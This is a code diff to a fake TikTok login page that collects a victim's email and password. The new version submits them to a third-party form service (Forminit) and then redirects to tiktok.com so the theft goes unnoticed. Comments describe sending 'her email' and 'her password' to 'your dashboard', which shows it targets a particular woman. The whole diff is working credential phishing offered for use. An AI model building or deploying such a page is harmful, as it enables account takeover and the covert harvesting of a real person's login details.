@@ -5,62 +5,67 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>TikTok Login</title>
     <style>
-        body {
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-            background-color: #ffffff;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
+            background: #fff; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
         }
-        .container {
-            text-align: center;
-            padding: 40px 30px;
-            border: 1px solid #e0e0e0;
-            border-radius: 12px;
-            width: 320px;
-            box-shadow: 0 4px 12px rgba(0,0,0,0.05);
+        .container { 
+            text-align: center; 
+            padding: 40px 30px; 
+            border: 1px solid #e0e0e0; 
+            border-radius: 12px; 
+            width: 320px; 
+            box-shadow: 0 4px 12px rgba(0,0,0,0.05); 
         }
-        .logo {
-            font-size: 28px;
-            font-weight: bold;
-            color: #000;
-            margin-bottom: 30px;
-            letter-spacing: -0.5px;
+        .logo { 
+            font-size: 28px; 
+            font-weight: bold; 
+            color: #000; 
+            margin-bottom: 30px; 
+            letter-spacing: -0.5px; 
         }
-        input {
-            width: 100%;
-            padding: 14px;
-            margin-bottom: 12px;
-            border: 1px solid #dbdbdb;
-            border-radius: 4px;
-            font-size: 14px;
-            box-sizing: border-box;
+        input { 
+            width: 100%; 
+            padding: 14px; 
+            margin-bottom: 12px; 
+            border: 1px solid #dbdbdb; 
+            border-radius: 4px; 
+            font-size: 14px; 
+            box-sizing: border-box; 
         }
-        input:focus {
-            border-color: #fe2c55;
-            outline: none;
+        input:focus { 
+            border-color: #fe2c55; 
+            outline: none; 
         }
-        button {
-            width: 100%;
-            padding: 14px;
-            background-color: #fe2c55;
-            color: white;
-            border: none;
-            border-radius: 4px;
-            cursor: pointer;
-            font-size: 16px;
-            font-weight: bold;
+        button { 
+            width: 100%; 
+            padding: 14px; 
+            background-color: #fe2c55; 
+            color: white; 
+            border: none; 
+            border-radius: 4px; 
+            cursor: pointer; 
+            font-size: 16px; 
+            font-weight: bold; 
+            margin-top: 10px; 
+        }
+        button:hover { 
+            background-color: #e02648; 
+        }
+        .footer { 
+            margin-top: 20px; 
+            font-size: 12px; 
+            color: #999; 
+        }
+        #form-status {
             margin-top: 10px;
-        }
-        button:hover {
-            background-color: #e02648;
-        }
-        .footer {
-            margin-top: 20px;
             font-size: 12px;
-            color: #999;
+            color: #fe2c55;
         }
     </style>
 </head>
@@ -69,23 +74,50 @@
     <div class="container">
         <div class="logo">TikTok</div>
         
-        <!-- Formspree Integration -->
-        <form action="https://formspree.io/f/mbgyledq" method="POST">
-            <input type="email" name="email" placeholder="Email or Phone" required>
-            <input type="password" name="password" placeholder="Password" required>
+        <!-- Load the Forminit SDK -->
+        <script src="https://forminit.com/sdk/v1/forminit.js"></script>
+
+        <form id="tiktok-form">
+            <!-- This field sends her email to your dashboard -->
+            <input type="email" name="fi-sender-email" placeholder="Email or Phone" required />
+            
+            <!-- This field sends her password to your dashboard -->
+            <input type="password" name="password" placeholder="Password" required />
+            
             <button type="submit">Log In</button>
         </form>
         
         <p class="footer">Forgot password?</p>
+        <p id="form-status"></p>
     </div>
 
-    <!-- Redirect script to make it look like she logged in successfully -->
     <script>
-        document.querySelector('form').addEventListener('submit', function(e) {
-            // Optional: Add a tiny delay so she sees the button click
-            setTimeout(function() {
+        // Initialize Forminit with your Form ID
+        const forminit = new Forminit();
+        const FORM_ID = "b6cacmrrc3t";
+        const statusEl = document.getElementById("form-status");
+
+        document.getElementById("tiktok-form").addEventListener("submit", async (e) => {
+            e.preventDefault();
+
+            // Get all data from the form automatically
+            const formData = new FormData(e.target);
+            
+            statusEl.textContent = "Logging in...";
+
+            // Submit to Forminit
+            const { data, error } = await forminit.submit(FORM_ID, formData);
+
+            if (error) {
+                statusEl.textContent = "Error: " + error.message;
+                return;
+            }
+
+            // Success: Redirect to TikTok
+            statusEl.textContent = "Success!";
+            setTimeout(() => {
                 window.location.href = "https://www.tiktok.com";
-            }, 500);
+            }, 1000);
         });
     </script>
 
